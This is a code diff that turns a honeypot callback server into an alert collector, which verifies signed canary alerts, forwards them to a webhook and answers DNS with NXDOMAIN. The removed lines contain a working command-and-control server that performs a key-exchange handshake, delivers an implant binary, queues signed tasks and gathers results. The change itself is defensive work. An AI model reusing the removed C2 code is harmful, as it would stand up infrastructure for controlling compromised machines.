@@ -1,27 +1,18 @@
 #!/usr/bin/env python3
-"""Shared callback sink for ARTEX honeypot lures. Logs every request as one JSON line and answers "ok\\n".
+"""Alert collector for ARTEX honeypot lures. Logs every request as one JSON line and answers "ok\\n".
 Payloads hit  http://$C2_HOST:$C2_PORT/<anything>  (any method, any path).
 
-Lab C2, protocol v2 (enabled when <c2dir>/v2/conf.json and <c2dir>/v2/dh.json exist).
-Every request is still logged first, and every request that is not a *valid* C2 message gets the very same
-answer as any other path: 200, text/plain, "ok\\n". Only two things get a different answer:
-  * a valid handshake (POST <path>, body 0x01 | A | sealed hello) from a gate-matching canary that is REGISTERED
-    (reg/<canary>.json, created by `c2ctl.py register`), whose registration has not expired and has not been used
-    yet (one session per registration: first handshake wins, every later one is refused and raises an alert);
-  * a valid session message (POST <path>, body 0x02 | sid | sealed msg) for a live session, with a fresh sequence
-    number.
-Key exchange: RFC 3526 MODP-2048. A = g^x (loader, fresh), S = g^s (server static, dh.json, never leaves the VPS),
-B = g^y (server, fresh per session, discarded). Hello sealed under H("h0"|g^xs|A); reply and implant sealed under
-k1 = H("h1"|g^xs|g^xy|A|B); m = HMAC(K_c, "sess"|A|B|canary) where K_c is the per-canary random value created
-at registration on this host only; session key K = H("k"|k1|m|canary), sid = H("sid"|A|B|m)[:16].
-Session keys live in this process only (a restart drops live sessions). The server never signs anything: the
-implant (implant.bin) is pinned by SHA-256 in the loader, every task (queue/<sid>/<id>.json) arrives pre-signed
-by the operator's RSA key.
-State under <c2dir>/v2: conf.json dh.json implant.bin reg/ sessions/ queue/<sid>/ delivered/<sid>/
-results/<canary>/<sid>/ timeline.jsonl alerts.jsonl hsA.txt.
-usage: callback.py [log] [port] [c2dir]"""
-import base64, hashlib, hmac, json, os, re, sys, threading, time, urllib.parse
+The collector verifies signed alerts and raises an alert; it never delivers anything. Every request is logged
+first, and every request that is not a *valid* alert gets the very same answer as any other path: 200,
+text/plain, "ok\\n". An alert is POST <conf path>, body 0x03 | nonce | sealed JSON | mac, sealed under the
+alert key (common/alert.py). Bad MAC, malformed, stale and replayed alerts are logged but never alert.
+State under <c2dir>/v2: conf.json (path, alert_key, max_skew, optional dns_domain/dns_port/alert_webhook) reg/ timeline.jsonl alerts.jsonl alertN.txt.
+usage: server.py [log] [port] [c2dir]"""
+import base64, hashlib, json, os, re, socket, sys, threading, time, urllib.request
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+sys.path.insert(0, "/app")
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from common.alert import open_http, nonce_of, verify_fields, dns_check  # noqa: E402  (X/W/O live there only)
 
 LOG = sys.argv[1] if len(sys.argv) > 1 else "/state/callbacks.jsonl"
 PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 18080
@@ -31,28 +22,34 @@ MAXB = 65536
 C2MAXB = 1 << 20
 ID_RX = re.compile(r"[A-Za-z0-9_.-]{1,64}")
 H = hashlib.sha256
-P = int("ffffffffffffffffc90fdaa22168c234c4c6628b80dc1cd129024e088a67cc74020bbea63b139b22514a08798e3404dd"
-        "ef9519b3cd3a431b302b0a6df25f14374fe1356d6d51c245e485b576625e7ec6f44c42e9a637ed6b0bff5cb6f406b7ed"
-        "ee386bfb5a899fa5ae9f24117c4b1fe649286651ece45b3dc2007cb8a163bf0598da48361c55d39a69163fa8fd24cf5f"
-        "83655d23dca3ad961c62f356208552bb9ed529077096966d670c354e4abc9804f1746c08ca18217c32905e462e36ce3b"
-        "e39e772c180e86039b2783a2ec07a28fb5c55df06f4c52c9de2bcbf6955817183995497cea956ae515d2261898fa0510"
-        "15728e5a8aacaa68ffffffffffffffff", 16)
 try:
     with open(os.path.join(V2, "conf.json")) as _f:
         _C = json.load(_f)
-    with open(os.path.join(V2, "dh.json")) as _f:
-        DHS = int(json.load(_f)["s"], 16)
-    PATH, GATE, LIFE = _C["path"], re.compile(_C["gate"]), int(_C["life"])
-except Exception:
-    PATH = GATE = DHS = None
-    LIFE = 0
-LOCK = threading.Lock()
-SESS = {}
+    PATH = _C["path"]
+    BK = bytes.fromhex(_C["alert_key"])
+    MAX_SKEW = int(_C.get("max_skew", 300))
+    if not PATH or len(BK) != 32:
+        raise ValueError("path empty or alert_key not 32 bytes")
+except Exception as _e:
+    # Fail loud: a missing/empty alert_key used to be swallowed into BK=None, which SILENTLY disabled alert
+    # verification. Refuse to start instead -- mkconf (first start) must have written a valid alert_key + path.
+    sys.exit("server.py: refusing to start: cannot load a valid alert config from %s "
+             "(alert_key + path required): %s" % (os.path.join(V2, "conf.json"), _e))
+DNS_DOMAIN = _C.get("dns_domain") or None
 try:
-    with open(os.path.join(V2, "hsA.txt")) as _f:
-        SEENA = set(_f.read().split())
+    DNS_PORT = int(_C.get("dns_port", 53))
+except (TypeError, ValueError):
+    # Guard the one conf field parsed outside the try above: a malformed dns_port must not crash the collector.
+    DNS_PORT = 53
+    sys.stderr.write("server.py: malformed dns_port in conf.json; falling back to 53\n")
+WEBHOOK = _C.get("alert_webhook") or os.environ.get("ARTEXPOT_ALERT_WEBHOOK") or None
+LOCK = threading.Lock()
+WLOCK = threading.Lock()
+try:
+    with open(os.path.join(V2, "alertN.txt")) as _f:
+        SEENN = set(_f.read().split())
 except OSError:
-    SEENA = set()
+    SEENN = set()
 
 
 # ------------------------------------------------------------------ helpers
@@ -74,38 +71,34 @@ def _now():
 def ev(kind, alert=False, **kw):
     t, iso = _now()
     rec = dict({"t": round(t, 3), "iso": iso, "ev": kind}, **kw)
-    line = json.dumps(rec, ensure_ascii=False) + "\n"
-    with open(os.path.join(V2, "timeline.jsonl"), "a") as f:
-        f.write(line)
     if alert:
-        with open(os.path.join(V2, "alerts.jsonl"), "a") as f:
+        rec["alert"] = True
+    line = json.dumps(rec, ensure_ascii=False) + "\n"
+    with WLOCK:
+        with open(os.path.join(V2, "timeline.jsonl"), "a") as f:
             f.write(line)
+        if alert:
+            with open(os.path.join(V2, "alerts.jsonl"), "a") as f:
+                f.write(line)
+    if alert and WEBHOOK:
+        threading.Thread(target=forward_alert, args=(rec,), daemon=True).start()
 
 
-def X(k, n, m):
-    L = len(m)
-    s = b"".join(H(k + n + i.to_bytes(8, "big")).digest() for i in range(L // 32 + 1))[:L]
-    return (int.from_bytes(m, "big") ^ int.from_bytes(s, "big")).to_bytes(L, "big")
-
-
-def W(k, a, m):
-    n = os.urandom(16)
-    m = X(H(b"e" + k).digest(), n, m)
-    return n + m + hmac.new(H(b"m" + k).digest(), a + n + m, "sha256").digest()
-
-
-def O(k, a, v):
-    n, m = v[:16], v[16:-32]
-    if len(v) < 48 or not hmac.compare_digest(v[-32:], hmac.new(H(b"m" + k).digest(), a + n + m, "sha256").digest()):
-        raise ValueError("mac")
-    return X(H(b"e" + k).digest(), n, m)
-
-
-def _chain(e):
+def forward_alert(rec):
+    """One short-timeout JSON POST to the SOC webhook. Logs a bounded failure line; never raises or recurses."""
     try:
-        return bytes.fromhex(str(e))[:4096].decode("utf-8", "replace")
-    except ValueError:
-        return "<undecodable %d chars>" % len(str(e))
+        r = urllib.request.Request(WEBHOOK, data=json.dumps(rec, ensure_ascii=False).encode(), method="POST",
+                                   headers={"Content-Type": "application/json"})
+        urllib.request.urlopen(r, timeout=3).close()
+    except Exception as e:
+        # ev("error", ...) carries alert=False, so it never re-enters forward_alert -- no recursion. Guard anyway.
+        try:
+            ev("error", err="webhook delivery failed: " + repr(e)[:200])
+        except Exception:
+            try:
+                sys.stderr.write("server.py: webhook delivery failed (and could not be logged)\n")
+            except Exception:
+                pass
 
 
 def _short(s, n=300):
@@ -113,178 +106,107 @@ def _short(s, n=300):
     return s[:n]
 
 
-# ------------------------------------------------------------------ handshake
-def handshake(body, src, ua):
-    A = body[1:257]
-    a = int.from_bytes(A, "big")
-    if not 1 < a < P - 1:
-        ev("unauth", why="hs-range", src=src, ua=ua, authed=False, blen=len(body))
-        return None
-    Z = pow(a, DHS, P).to_bytes(256, "big")
+# ------------------------------------------------------------------ alert
+def handle_alert(body, src, ua):
     try:
-        hello = json.loads(O(H(b"h0" + Z + A).digest(), b"hs", body[257:]))
-        assert isinstance(hello, dict)
-    except Exception:
-        ev("unauth", why="hs-mac", src=src, ua=ua, authed=False, blen=len(body))
-        return None
-    can = str(hello.get("c", ""))[:160]
-    hA = H(A).hexdigest()
-    info = {"canary": can, "src": src, "ua": ua, "tok": _short(hello.get("t", ""), 80), "pid": hello.get("p"),
-            "cmd": _short(hello.get("a", "")), "chain": _chain(hello.get("e", "")), "hello_ts": hello.get("ts"),
-            "a_hash": hA[:16]}
-    now = time.time()
+        d = open_http(BK, body)
+    except ValueError as e:
+        ev("alert_bad", authed=False, why=str(e)[:40], src=src, ua=ua, blen=len(body))
+        return
+    why = verify_fields(d, now=time.time(), max_skew=MAX_SKEW)
+    if why:
+        ev("alert_bad", authed=True, why=why, src=src, ua=ua, blen=len(body))
+        return
+    n = nonce_of(body).hex()
     with LOCK:
-        if hA in SEENA:
-            ev("hs_refused", why="replay", authed=False, alert=True, **info)
-            return None
-        SEENA.add(hA)
-        with open(os.path.join(V2, "hsA.txt"), "a") as f:
-            f.write(hA + "\n")
-        ts = hello.get("ts")
-        if not isinstance(ts, (int, float)) or abs(now - ts) > 300:
-            ev("hs_refused", why="stale", authed=False, **info)
-            return None
-        if not GATE.fullmatch(can):
-            ev("hs_refused", why="gate", authed=False, alert=True, **info)
-            return None
-        rp = os.path.join(V2, "reg", can + ".json")
-        try:
-            with open(rp) as f:
-                reg = json.load(f)
-        except Exception:
-            ev("hs_refused", why="unregistered", authed=False, alert=True, **info)
-            return None
-        if now >= reg.get("na", 0):
-            ev("hs_refused", why="registration-expired", authed=False, alert=True, **info)
-            return None
-        if reg.get("used", 0) >= reg.get("max", 1):
-            ev("hs_refused", why="second-handshake", authed=False, alert=True, first_sids=reg.get("sids", []), **info)
-            return None
-        try:
-            with open(os.path.join(V2, "implant.bin"), "rb") as f:
-                imp = f.read()
-        except OSError:
-            ev("hs_refused", why="no-implant", authed=False, alert=True, **info)
-            return None
-        y = int.from_bytes(os.urandom(32), "big")
-        B = pow(2, y, P).to_bytes(256, "big")
-        Y = pow(a, y, P).to_bytes(256, "big")
-        del y
-        k1 = H(b"h1" + Z + Y + A + B).digest()
-        m = hmac.new(bytes.fromhex(reg["kc"]), b"sess" + A + B + can.encode(), "sha256").digest()
-        K = H(b"k" + k1 + m + can.encode()).digest()
-        sid = H(b"sid" + A + B + m).digest()[:16]
-        reg["used"] = reg.get("used", 0) + 1
-        reg.setdefault("sids", []).append(sid.hex())
-        _wjson(rp, reg)
-        end = now + LIFE + 60
-        SESS[sid] = {"canary": can, "kc": H(K + b"c2s").digest(), "ks": H(K + b"s2c").digest(), "q": 0, "end": end,
-                     "polls": 0}
-        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), implant_sha256=H(imp).hexdigest())
-        _wjson(os.path.join(V2, "sessions", sid.hex() + ".json"), meta)
-        ev("hs_ok", authed=True, sid=sid.hex(), **info)
-        ev("implant_sent", authed=True, sid=sid.hex(), canary=can, bytes=len(imp), sha256=meta["implant_sha256"])
-    return B + W(k1, b"hr", m + imp)
+        if n in SEENN:
+            ev("alert_replay", authed=True, src=src, ua=ua, hp=_short(d["hp"], 80), can=_short(d["can"], 160))
+            return
+        SEENN.add(n)
+        with open(os.path.join(V2, "alertN.txt"), "a") as f:
+            f.write(n + "\n")
+    can = _short(d["can"], 160)
+    attributed = bool(ID_RX.fullmatch(can)) and os.path.exists(os.path.join(V2, "reg", can + ".json"))
+    ev("alert", alert=True, authed=True, src=src, ua=ua, hp=_short(d["hp"], 80), can=can,
+       attributed=attributed, ctx=d["ctx"])
 
 
-# ------------------------------------------------------------------ session messages
-def _deliver(sidhex, can):
-    qd = os.path.join(V2, "queue", sidhex)
-    try:
-        names = sorted(n for n in os.listdir(qd) if n.endswith(".json") and not n.startswith("."))
-    except OSError:
-        return []
-    out, size = [], 0
-    for n in names[:8]:
-        fp = os.path.join(qd, n)
-        try:
-            with open(fp) as f:
-                b = json.load(f)
-        except Exception:
-            continue
-        sz = len(b.get("p", "")) + len(b.get("s", ""))
-        if out and size + sz > 24 << 20:
+# ------------------------------------------------------------------ dns
+def _qname(pkt):
+    """Parse the first question: (qname, end_offset) or None. No compression pointers allowed in a question."""
+    if len(pkt) < 17 or int.from_bytes(pkt[4:6], "big") < 1:
+        return None
+    i, labs = 12, []
+    while True:
+        if i >= len(pkt):
+            return None
+        n = pkt[i]
+        if n == 0:
+            i += 1
             break
-        out.append({"p": b["p"], "s": b["s"]})
-        size += sz
-        dd = os.path.join(V2, "delivered", sidhex)
-        os.makedirs(dd, exist_ok=True)
-        os.replace(fp, os.path.join(dd, n))
-        ev("delivered", authed=True, sid=sidhex, canary=can, id=b.get("id"), file=n,
-           payload_sha256=H(base64.b64decode(b["p"])).hexdigest(), bytes=sz)
-    return out
-
-
-def session(body, src, ua):
-    sid = body[1:17]
-    with LOCK:
-        for k in [k for k, s in SESS.items() if time.time() > s["end"] + 120]:
-            ev("session_dropped", sid=k.hex(), canary=SESS[k]["canary"], polls=SESS[k]["polls"])
-            del SESS[k]
-        s = SESS.get(sid)
-    if not s:
-        ev("unauth", why="no-session", sid=sid.hex(), src=src, ua=ua, authed=False, blen=len(body))
-        return None
-    sidhex, can = sid.hex(), s["canary"]
-    if time.time() > s["end"]:
-        ev("unauth", why="session-expired", sid=sidhex, canary=can, src=src, ua=ua, authed=False)
-        return None
-    try:
-        j = json.loads(O(s["kc"], b"c2s" + sid, body[17:]))
-        assert isinstance(j, dict)
-    except Exception:
-        ev("unauth", why="session-mac", sid=sidhex, canary=can, src=src, ua=ua, authed=False, blen=len(body))
-        return None
-    q = j.get("q")
-    with LOCK:
-        if not isinstance(q, int) or q <= s["q"]:
-            ev("unauth", why="replay", sid=sidhex, canary=can, src=src, ua=ua, authed=False, q=q, last_q=s["q"])
+        if n > 63 or i + 1 + n > len(pkt):
             return None
-        s["q"] = q
-    m = j.get("m")
-    base = {"authed": True, "sid": sidhex, "canary": can, "src": src, "ua": ua, "q": q}
-    if m == "hi":
-        ev("implant_hi", **base, **{k: j.get(k) for k in ("pid", "ppid", "uid", "py", "ih", "tok", "dumpable", "node", "rel", "hs_dt")})
-    elif m == "p":
-        s["polls"] += 1
-        ev("poll", **base, up=j.get("up"), bad=j.get("bad"), uni=j.get("uni"), err=j.get("err"))
-    elif m in ("r", "x"):
-        tid = str(j.get("id", ""))
-        if not ID_RX.fullmatch(tid):
-            tid = "bad-id-" + H(tid.encode()).hexdigest()[:12]
-        t, iso = _now()
-        rec = dict(j, id=tid, ts=iso, t_recv=round(t, 3), src=src, sid=sidhex, canary=can)
-        rd = os.path.join(V2, "results", can, sidhex)
-        if m == "r":
-            _wjson(os.path.join(rd, tid + ".json"), rec, overwrite=False)
-            ev("result", **base, id=tid, rc=j.get("rc"), dt=j.get("dt"), h=j.get("h"), n=j.get("n"), out_bytes=len(j.get("o", "")))
-        else:
-            _wjson(os.path.join(rd, tid + ".rej.json"), rec, overwrite=False)
-            ev("task_rejected", **base, id=tid, why=j.get("why"), h=j.get("h"))
-    elif m == "bye":
-        ev("bye", **base)
-    else:
-        ev("msg", **base, m=_short(m, 20))
-    tasks = _deliver(sidhex, can)
-    out = W(s["ks"], b"s2c" + sid, json.dumps({"q": q, "t": tasks, "now": time.time()}).encode())
-    flip = os.path.join(V2, "queue", sidhex, ".ctflip")
-    if can.startswith("selftest-") and os.path.exists(flip):   # self-test only: corrupt one reply in transit
-        os.unlink(flip)
-        b = bytearray(out)
-        b[20] ^= 0x01
-        out = bytes(b)
-        ev("selftest_ctflip", **base)
-    return out
+        labs.append(pkt[i + 1:i + 1 + n].decode("latin-1"))
+        i += 1 + n
+        if i > 255:
+            return None
+    if i + 4 > len(pkt):
+        return None
+    return ".".join(labs), i + 4
+
+
+def dns_reply(pkt):
+    """Always an answer: NXDOMAIN with an empty answer section (FORMERR if the question is unparseable)."""
+    tid = pkt[:2] if len(pkt) >= 2 else b"\0\0"
+    rd = pkt[2] & 1 if len(pkt) > 2 else 0
+    q = _qname(pkt)
+    if q is None:
+        return tid + bytes([0x80 | rd, 1]) + b"\0" * 8
+    return tid + bytes([0x84 | rd, 3]) + b"\0\x01\0\0\0\0\0\0" + pkt[12:q[1]], q[0]
+
+
+def dns_serve(port, domain, sock=None):
+    if sock is None:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        sock.bind(("0.0.0.0", port))
+    while True:
+        try:
+            pkt, addr = sock.recvfrom(1500)
+            if len(pkt) > 2 and (pkt[2] & 0x80):
+                continue   # QR=1: a response, not a query -- drop it so two responders can't ping-pong
+            r = dns_reply(pkt)
+            out, qn = r if isinstance(r, tuple) else (r, None)
+            try:
+                sock.sendto(out, addr)
+            except Exception:
+                pass       # the reply is pure camouflage; a failed send must NOT skip a valid alert below
+            if qn is None:
+                continue
+            res = dns_check(BK, qn, domain)
+            if not res:
+                continue
+            can, n8 = res
+            with LOCK:
+                key = "d:%s:%s" % (can, n8.hex())
+                if key in SEENN:
+                    continue
+                SEENN.add(key)
+                with open(os.path.join(V2, "alertN.txt"), "a") as f:
+                    f.write(key + "\n")
+            can = _short(can, 160)
+            attributed = bool(ID_RX.fullmatch(can)) and os.path.exists(os.path.join(V2, "reg", can + ".json"))
+            ev("alert", alert=True, authed=True, src=addr[0], hp="dns", can=can, attributed=attributed,
+               transport="dns")
+        except Exception:
+            time.sleep(0.01)
 
 
 def c2(method, body, src, ua):
     if method != "POST":
         ev("unauth", why="method", method=method, src=src, ua=ua, authed=False)
         return None
-    if len(body) >= 1 + 256 + 48 and body[0] == 1:
-        return handshake(body, src, ua)
-    if len(body) >= 1 + 16 + 48 and body[0] == 2:
-        return session(body, src, ua)
+    if body[:1] == b"\x03":
+        return handle_alert(body, src, ua)
     ev("unauth", why="format", src=src, ua=ua, authed=False, blen=len(body), body_sha=H(body).hexdigest()[:16])
     return None
 
@@ -292,8 +214,15 @@ def c2(method, body, src, ua):
 class H_(BaseHTTPRequestHandler):
     def _h(self):
         n = int(self.headers.get("Content-Length") or 0)
-        isc2 = PATH is not None and self.path.split("?", 1)[0] == PATH
-        body = self.rfile.read(min(n, C2MAXB if isc2 else MAXB)) if n else b""
+        isc2 = PATH is not None and BK is not None and self.path.split("?", 1)[0] == PATH
+        cap = C2MAXB if isc2 else MAXB
+        body = self.rfile.read(min(n, cap)) if n else b""
+        left = min(n - cap, 16 << 20)   # drain oversized posts so the client gets the answer, not a RST
+        while left > 0:
+            chunk = self.rfile.read(min(65536, left))
+            if not chunk:
+                break
+            left -= len(chunk)
         rec = {"ts": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime()), "src": self.client_address[0],
                "method": self.command, "path": self.path, "headers": dict(self.headers),
                "body": body[:MAXB].decode("utf-8", "replace")}
@@ -302,21 +231,26 @@ class H_(BaseHTTPRequestHandler):
             rec["body_b64"], rec["blen"] = True, len(body)
         with open(LOG, "a") as f:
             f.write(json.dumps(rec, ensure_ascii=False) + "\n")
-        out, ctype = b"ok\n", "text/plain"
         if isc2:
+            # Collector-path requests are handled for their side effects only (logging / raising an alert);
+            # c2() never returns a body. Every request -- valid alert or not -- gets the same "ok\n" camouflage.
             try:
-                r = c2(self.command, body, rec["src"], self.headers.get("User-Agent", ""))
+                c2(self.command, body, rec["src"], self.headers.get("User-Agent", ""))
             except Exception as e:
-                r = None
                 try:
                     ev("error", err=repr(e)[:300])
                 except Exception:
                     pass
-            if r is not None:
-                out, ctype = r, "application/octet-stream"
-        self.send_response(200); self.send_header("Content-Type", ctype); self.end_headers()
-        self.wfile.write(out)
+        self.send_response(200); self.send_header("Content-Type", "text/plain"); self.end_headers()
+        self.wfile.write(b"ok\n")
     do_GET = do_POST = do_PUT = do_HEAD = _h
     def log_message(self, *a): pass
 
+if DNS_DOMAIN and BK is not None:
+    try:
+        _u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        _u.bind(("0.0.0.0", DNS_PORT))
+        threading.Thread(target=dns_serve, args=(DNS_PORT, DNS_DOMAIN, _u), daemon=True).start()
+    except Exception as e:
+        ev("error", err="dns bind: " + repr(e)[:200])
 ThreadingHTTPServer(("0.0.0.0", PORT), H_).serve_forever()
